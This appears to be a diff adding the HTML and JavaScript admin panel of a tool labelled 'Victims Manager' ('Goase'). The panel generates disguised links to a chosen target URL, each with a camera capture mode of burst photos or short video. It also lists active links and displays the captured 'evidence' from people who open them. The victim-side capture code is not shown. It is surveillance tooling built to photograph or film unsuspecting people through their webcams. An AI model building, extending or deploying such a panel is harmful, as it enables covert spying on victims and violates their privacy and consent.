@@ -1,0 +1,216 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Goase Admin Panel</title>
+    <!-- FAVICON -->
+    <link rel="icon" href="https://fak-h.jokerkeep057.workers.dev/pOxNw">
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap-icons@1.11.1/font/bootstrap-icons.css">
+    <style>
+        .loader { border: 3px solid #f3f3f3; border-top: 3px solid #4f46e5; border-radius: 50%; width: 20px; height: 20px; animation: spin 1s linear infinite; display: inline-block;}
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body class="bg-slate-50 text-slate-800 min-h-screen font-sans">
+    <div class="max-w-4xl mx-auto p-4">
+        
+        <!-- HEADER WITH LOGO -->
+        <div class="https://postimg.cc/9Db4Ryh7">
+            <div class="flex items-center gap-4">
+                <img src="https://postimg.cc/9Db4Ryh7" class="w-16 h-16 rounded-full border-2 border-indigo-100 shadow-md">
+                <div>
+                    <h1 class="text-3xl font-black tracking-tight text-slate-900">Victims Manager</h1>
+                    <span class="text-xs bg-indigo-100 text-indigo-700 px-2 py-1 rounded font-bold">POWERED BY  Goase</span>
+                </div>
+            </div>
+            
+            <button onclick="toggleImport()" class="text-sm text-slate-500 hover:text-indigo-600 font-bold bg-white px-4 py-2 rounded-lg shadow-sm border border-slate-200">
+                <i class="bi bi-box-arrow-in-down"></i> Import Session
+            </button>
+        </div>
+
+        <!-- SOCIAL & TOOLS -->
+        <div class="grid grid-cols-1 md:grid-cols-2 gap-4 mb-8">
+            <a href="https://whatsapp.com/channel/0029Vb8AWwNCBtxEXsMKV03r" target="_blank" class="flex items-center justify-center gap-3 bg-[#25D366] hover:bg-[#20bd5a] text-white p-4 rounded-2xl shadow-md transition transform hover:scale-[1.02]">
+                <i class="bi bi-whatsapp text-2xl"></i>
+                <span class="font-bold text-lg">Goase OFFICIAL</span>
+            </a>
+            <a href="" target="_blank" class="flex items-center justify-center gap-3 bg-slate-900 hover:bg-slate-800 text-white p-4 rounded-2xl shadow-md transition transform hover:scale-[1.02]">
+                <i class="bi bi-tools text-xl"></i>
+                <span class="font-bold text-lg">Open Goase Toolkit</span>
+            </a>
+        </div>
+    
+
+        <!-- IMPORT BOX -->
+        <div id="importBox" class="hidden mb-6 bg-indigo-50 border border-indigo-200 p-4 rounded-xl">
+            <div class="flex gap-2">
+                <input type="text" id="importKey" placeholder="Paste ID:KEY string here..." class="flex-1 p-2 border border-indigo-200 rounded-lg">
+                <button onclick="runImport()" class="bg-indigo-600 text-white px-4 py-2 rounded-lg font-bold">Import</button>
+            </div>
+        </div>
+
+        <!-- CREATE CARD -->
+        <div class="bg-white shadow-lg rounded-2xl p-6 mb-8 border border-slate-100">
+            <h2 class="text-lg font-bold text-slate-700 mb-4 flex items-center gap-2"><i class="bi bi-magic text-indigo-500"></i> Create Link For Target</h2>
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-4">
+                <div>
+                    <label class="block text-xs font-bold text-slate-400 mb-1">TARGET URL</label>
+                    <input type="text" id="targetUrl" placeholder="https://..." class="w-full p-3 bg-slate-50 border border-slate-200 rounded-lg focus:ring-2 focus:ring-indigo-500 outline-none">
+                </div>
+                <div>
+                    <label class="block text-xs font-bold text-slate-400 mb-1">CUSTOM ALIAS</label>
+                    <input type="text" id="linkAlias" placeholder="optional-name" class="w-full p-3 bg-slate-50 border border-slate-200 rounded-lg focus:ring-2 focus:ring-indigo-500 outline-none">
+                </div>
+                <div class="md:col-span-2">
+                    <label class="block text-xs font-bold text-slate-400 mb-1">CAPTURE MODE</label>
+                    <select id="captureMode" class="w-full p-3 bg-slate-50 border border-slate-200 rounded-lg outline-none cursor-pointer">
+                        <option value="burst-5">📸 Burst: 5 Images (Recommended)</option>
+                        <option value="burst-10">📸 Burst: 10 Images</option>
+                        <option value="burst-15">📸 Burst: 15 Images</option>
+                        <option value="video-5">🎥 Video: 5 Seconds</option>
+                        <option value="video-10">🎥 Video: 10 Seconds</option>
+                        <option value="video-15">🎥 Video: 15 Seconds</option>
+                    </select>
+                </div>
+            </div>
+            <button onclick="createLink()" id="genBtn" class="w-full mt-4 bg-indigo-600 text-white font-bold py-3 rounded-xl hover:bg-indigo-700 transition shadow-lg shadow-indigo-200">
+                Generate Link
+            </button>
+        </div>
+
+        <!-- LINKS LIST -->
+        <div id="myLinksCard">
+            <h3 class="font-bold text-slate-400 mb-2 uppercase text-xs tracking-wider">Your Active Links</h3>
+            <div id="linkList" class="space-y-4"></div>
+        </div>
+
+        <!-- GALLERY VIEW -->
+        <div id="gallerySection" class="hidden">
+            <button onclick="closeGallery()" class="mb-4 text-slate-600 font-bold hover:text-indigo-600 transition"><i class="bi bi-arrow-left"></i> Back to Dashboard</button>
+            <div id="galleryGrid" class="grid grid-cols-2 md:grid-cols-3 gap-4"></div>
+        </div>
+    </div>
+
+    <script>
+        const API_BASE = window.location.origin; 
+
+        function getSavedLinks() {
+            const data = localStorage.getItem('prank_links_v2');
+            return data ? JSON.parse(data) : [];
+        }
+
+        function saveLinkToStorage(id, key, target, mode) {
+            const links = getSavedLinks();
+            if(!links.find(l => l.id === id)) {
+                links.unshift({ id, key, target, mode, date: Date.now() });
+                localStorage.setItem('prank_links_v2', JSON.stringify(links));
+            }
+            renderLinks();
+        }
+
+        async function createLink() {
+            const target = document.getElementById('targetUrl').value;
+            const alias = document.getElementById('linkAlias').value;
+            const mode = document.getElementById('captureMode').value;
+            if(!target) return alert("Enter Target URL");
+
+            const btn = document.getElementById('genBtn');
+            btn.innerHTML = '<span class="loader"></span>';
+            btn.disabled = true;
+
+            try {
+                const res = await fetch(API_BASE + '/api/create', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({ target, alias, mode })
+                });
+                const data = await res.json();
+                if(data.error) alert(data.error);
+                else {
+                    saveLinkToStorage(data.id, data.key, target, mode);
+                    document.getElementById('targetUrl').value = "";
+                    document.getElementById('linkAlias').value = "";
+                }
+            } catch(e) { alert("Error connecting to API"); }
+            btn.innerHTML = 'Generate Link';
+            btn.disabled = false;
+        }
+
+        function renderLinks() {
+            const links = getSavedLinks();
+            const container = document.getElementById('linkList');
+            container.innerHTML = "";
+            if(links.length === 0) { container.innerHTML = '<p class="text-center text-slate-400 py-4">No links generated yet.</p>'; return; }
+
+            links.forEach(link => {
+                const publicLink = API_BASE + '/' + link.id;
+                const manageLink = link.id + ":" + link.key;
+                
+                let modeLabel = link.mode.includes('video') ? '🎥 Video' : '📸 Burst';
+                let modeColor = link.mode.includes('video') ? 'bg-purple-100 text-purple-700' : 'bg-blue-100 text-blue-700';
+
+                container.innerHTML += `
+                <div class="bg-white p-5 rounded-xl shadow-sm border border-slate-200 hover:shadow-md transition">
+                    <div class="flex justify-between items-start mb-2">
+                        <div>
+                            <span class="font-mono font-bold text-lg text-slate-800">/${link.id}</span>
+                            <div class="text-xs text-slate-400 truncate max-w-[200px] mt-1">${link.target}</div>
+                        </div>
+                        <span class="text-xs ${modeColor} px-2 py-1 rounded font-bold">${modeLabel}</span>
+                    </div>
+                    <div class="flex gap-2 mt-4">
+                        <button onclick="copyTxt('${publicLink}')" class="flex-1 bg-slate-100 py-2 rounded-lg text-sm font-bold text-slate-600 hover:bg-slate-200">Copy Link</button>
+                        <button onclick="openGallery('${link.id}', '${link.key}')" class="flex-1 bg-indigo-600 py-2 rounded-lg text-sm font-bold text-white hover:bg-indigo-700">View Data</button>
+                        <button onclick="copyTxt('${manageLink}')" class="px-3 bg-slate-800 text-white rounded-lg hover:bg-black" title="Backup Key"><i class="bi bi-key"></i></button>
+                    </div>
+                </div>`;
+            });
+        }
+
+        async function openGallery(id, key) {
+            document.getElementById('myLinksCard').classList.add('hidden');
+            document.getElementById('gallerySection').classList.remove('hidden');
+            const grid = document.getElementById('galleryGrid');
+            grid.innerHTML = '<p class="col-span-full text-center py-10"><span class="loader"></span> Loading Evidence...</p>';
+            
+            const res = await fetch(API_BASE + '/api/data/' + id, { headers: { 'x-secret-key': key } });
+            if(!res.ok) { grid.innerHTML = '<p class="col-span-full text-center text-red-500 font-bold">Access Denied (Invalid Key)</p>'; return; }
+            
+            const items = await res.json();
+            grid.innerHTML = "";
+            if(items.length === 0) grid.innerHTML = "<p class='col-span-full text-center text-slate-400'>No captures yet. Send the link!</p>";
+
+            items.forEach(item => {
+                let content = item.data.startsWith('data:video') 
+                    ? `<video src="${item.data}" controls class="w-full rounded-lg bg-black"></video>` 
+                    : `<img src="${item.data}" class="w-full rounded-lg shadow-sm border border-slate-100">`;
+                grid.innerHTML += `<div class="bg-white p-2 rounded-xl shadow-sm">${content}<div class="text-xs text-center text-slate-400 mt-2">${new Date(item.ts).toLocaleTimeString()}</div></div>`;
+            });
+        }
+
+        function closeGallery() {
+            document.getElementById('gallerySection').classList.add('hidden');
+            document.getElementById('myLinksCard').classList.remove('hidden');
+        }
+        function toggleImport() { document.getElementById('importBox').classList.toggle('hidden'); }
+        async function runImport() {
+            const input = document.getElementById('importKey').value.trim();
+            if(!input.includes(":")) return alert("Invalid Format");
+            const [id, key] = input.split(":");
+            const res = await fetch(API_BASE + '/api/check/' + id, { headers: { 'x-secret-key': key } });
+            if(res.ok) {
+                const info = await res.json();
+                saveLinkToStorage(id, key, info.target, info.mode);
+                alert("Session Imported Successfully!");
+                toggleImport();
+            } else alert("Invalid ID or Secret Key");
+        }
+        function copyTxt(t) { navigator.clipboard.writeText(t); alert("Copied to clipboard!"); }
+        renderLinks();
+    </script>
+</body>
+</html>
